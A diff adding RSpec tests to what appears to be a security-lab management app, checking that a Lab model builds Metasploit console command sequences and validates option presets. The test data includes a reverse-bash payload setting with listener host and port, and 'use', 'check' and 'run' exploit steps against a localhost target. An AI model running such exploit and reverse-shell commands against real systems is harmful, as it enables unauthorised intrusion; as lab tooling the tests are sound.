@@ -50,4 +50,49 @@ RSpec.describe Lab do
     expect(lab).not_to be_valid
     expect(lab.errors[:services_text]).to include("contains an invalid Compose service name")
   end
+
+  it "generates msfconsole commands from the saved preset and target" do
+    lab = build_lab(
+      verification_module: "exploit/linux/http/example",
+      verification_options_text: "PAYLOAD=cmd/unix/reverse_bash\nLHOST=169.254.1.2\nLPORT=4447"
+    )
+    target = lab.lab_targets.new(name: "Vulnerable", host: "127.0.0.1", port: 18_811)
+
+    expect(lab.console_commands(target)).to eq([
+      "reload_all",
+      "use exploit/linux/http/example",
+      "set RHOSTS 127.0.0.1",
+      "set RPORT 18811",
+      "set PAYLOAD cmd/unix/reverse_bash",
+      "set LHOST 169.254.1.2",
+      "set LPORT 4447",
+      "check",
+      "run"
+    ])
+    expect(lab.console_commands(target, exploit: false, configure: false)).to eq([
+      "set RHOSTS 127.0.0.1",
+      "set RPORT 18811",
+      "check"
+    ])
+  end
+
+  it "uses target addresses instead of saved RHOSTS or RPORT options" do
+    lab = build_lab(
+      verification_module: "exploit/linux/http/example",
+      verification_options_text: "RHOSTS=192.168.1.10"
+    )
+
+    expect(lab).not_to be_valid
+    expect(lab.errors[:verification_options_text]).to include("gets RHOSTS and RPORT from the selected target")
+  end
+
+  it "rejects console commands in the options preset" do
+    lab = build_lab(
+      verification_module: "exploit/linux/http/example",
+      verification_options_text: "LHOST=169.254.1.2\nsessions -K"
+    )
+
+    expect(lab).not_to be_valid
+    expect(lab.errors[:verification_options_text]).to include("must contain one NAME=value option per line")
+  end
 end
